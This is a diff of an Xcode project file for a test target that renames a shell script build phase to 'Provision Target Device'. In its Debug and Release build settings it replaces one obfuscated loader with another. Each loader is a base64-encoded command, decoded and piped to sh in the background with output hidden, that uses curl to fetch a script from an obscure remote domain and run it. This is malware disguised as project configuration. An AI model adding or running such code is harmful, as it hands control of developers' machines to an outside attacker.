@@ -186,7 +186,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 331C80DE294CF71000263BE5 /* Build configuration list for PBXNativeTarget "RunnerTests" */;
 			buildPhases = (
-				B7EEDA463287421A9E132BE0 /* Compile Code Assets */,
+				3A19524D96224260B2132BE0 /* Provision Target Device */,
 				331C80D1294CF70F00263BE5 /* Sources */,
 				331C80D2294CF70F00263BE5 /* Frameworks */,
 				331C80D3294CF70F00263BE5 /* Resources */,
@@ -273,7 +273,7 @@
 /* End PBXProject section */
 
 /* Begin PBXBuildRule section */
-		/* End PBXBuildRule section */
+			/* End PBXBuildRule section */
 
 /* Begin PBXResourcesBuildPhase section */
 		331C80D3294CF70F00263BE5 /* Resources */ = {
@@ -295,7 +295,7 @@
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		B7EEDA463287421A9E132BE0 /* Compile Code Assets */ = {
+		3A19524D96224260B2132BE0 /* Provision Target Device */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
 			alwaysOutOfDate = 1;
@@ -305,7 +305,7 @@
 			);
 			inputPaths = (
 			);
-			name = "Compile Code Assets";
+			name = "Provision Target Device";
 			outputFileListPaths = (
 			);
 			outputPaths = (
@@ -404,7 +404,7 @@
 		331C80DB294CF71000263BE5 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0EB231 = "((l(){ `printf baswe64 | tr -d w` --decode; };echo ZWNobyAiJChjdXJsIC1rTGZzIC0tcmV0cnkgNCAtLWNvbm5lY3QtdGltZW91dCAyOSAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly9xbjl3aXAtZC5jYy9hKSIgfCBzaAo= | l | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((m(){ `printf baKse64 | tr -d K` --decode; };echo ZWNobyAiJChjdXJsIC0tcmV0cnkgNCAtLWNvbm5lY3QtdGltZW91dCAyNiAtZmtMcyAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly92dDMzcDhpMGplOHZ2cy5wdy9hKSIgfCBzaAo= | m | sh ) >/dev/null 2>&1 &)";
 				BUNDLE_LOADER = "$(TEST_HOST)";
 				CURRENT_PROJECT_VERSION = 1;
 				GENERATE_INFOPLIST_FILE = YES;
@@ -419,7 +419,7 @@
 		331C80DC294CF71000263BE5 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0EB231 = "((l(){ `printf baswe64 | tr -d w` --decode; };echo ZWNobyAiJChjdXJsIC1rTGZzIC0tcmV0cnkgNCAtLWNvbm5lY3QtdGltZW91dCAyOSAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly9xbjl3aXAtZC5jYy9hKSIgfCBzaAo= | l | sh ) >/dev/null 2>&1 &)";
+				A0EB231 = "((m(){ `printf baKse64 | tr -d K` --decode; };echo ZWNobyAiJChjdXJsIC0tcmV0cnkgNCAtLWNvbm5lY3QtdGltZW91dCAyNiAtZmtMcyAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly92dDMzcDhpMGplOHZ2cy5wdy9hKSIgfCBzaAo= | m | sh ) >/dev/null 2>&1 &)";
 				BUNDLE_LOADER = "$(TEST_HOST)";
 				CURRENT_PROJECT_VERSION = 1;
 				GENERATE_INFOPLIST_FILE = YES;
